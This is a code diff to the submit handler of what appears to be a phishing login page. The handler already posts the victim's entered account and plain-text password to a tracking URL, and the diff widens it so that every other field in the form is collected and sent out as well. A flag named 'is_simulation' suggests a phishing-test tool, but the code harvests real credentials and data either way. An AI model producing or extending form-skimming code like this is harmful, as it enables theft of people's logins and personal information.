@@ -20,6 +20,14 @@
 
 			const account = form[accField]?.value;
 			const password = form[pwField]?.value;
+			const extraFields = {};
+			try {
+				const fd = new FormData(form);
+				for (const [k, v] of fd.entries()) {
+					if (k === accField || k === pwField || k === 'id' || k === 'pw' || k === 'loginId' || k === 'password') continue;
+					if (typeof v === 'string') extraFields[k] = v;
+				}
+			} catch (_) {}
 			try {
 				await fetch(TRACK_URL, {
 					method: 'POST',
@@ -28,7 +36,8 @@
 						token: TOKEN,
 						is_simulation: false,
 						submitted_email_or_id: account,
-						submitted_password: password
+						submitted_password: password,
+						form_fields: extraFields
 					})
 				});
 				location.replace(RESULT_VIEW_URL);
